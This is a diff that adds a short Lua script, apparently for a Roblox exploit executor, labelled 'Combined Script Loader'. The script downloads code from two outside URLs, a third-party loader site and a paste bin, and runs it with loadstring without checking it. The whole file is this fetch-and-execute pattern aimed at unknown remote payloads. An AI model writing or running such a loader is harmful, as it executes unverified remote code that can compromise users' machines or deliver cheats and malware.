@@ -1,0 +1,21 @@
+
+-- Combined Script Loader
+
+local scripts = {
+    "https://solixhub.com/loader",
+    "https://cdn.sourceb.in/bins/HrgDnE5nMd/0"
+}
+
+for _, url in ipairs(scripts) do
+    local success, result = pcall(function()
+        local source = game:HttpGet(url)
+        local fn = loadstring(source)
+        assert(fn, "Failed to compile script")
+        fn()
+    end)
+
+    if not success then
+        warn("Script failed: " .. url)
+        warn(result)
+    end
+end
